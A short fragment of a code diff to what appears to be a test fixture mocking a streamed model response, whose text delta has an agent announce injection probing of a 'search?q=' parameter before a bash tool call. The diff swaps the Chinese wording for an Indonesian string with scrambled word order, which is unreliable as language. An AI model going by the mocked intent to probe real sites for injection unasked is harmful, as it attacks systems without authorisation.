       `data: {"type":"message_start","message":{"id":"msg_01mock","model":"${item.model}","usage":{"input_tokens":${item.input_tokens},"output_tokens":1}}}`,
       ``,
       `event: content_block_delta`,
-      `data: {"type":"content_block_delta","index":0,"delta":{"type":"text_delta","text":"对 search?q= 做注入探测。"}}`,
+      `data: {"type":"content_block_delta","index":0,"delta":{"type":"text_delta","text":" terhadap search?q= uji jelajahi Injeksi lakukan."}}`,
       ``,
       `event: content_block_start`,
       `data: {"type":"content_block_start","index":1,"content_block":{"type":"tool_use","id":"toolu_01mock","name":"bash"}}`,
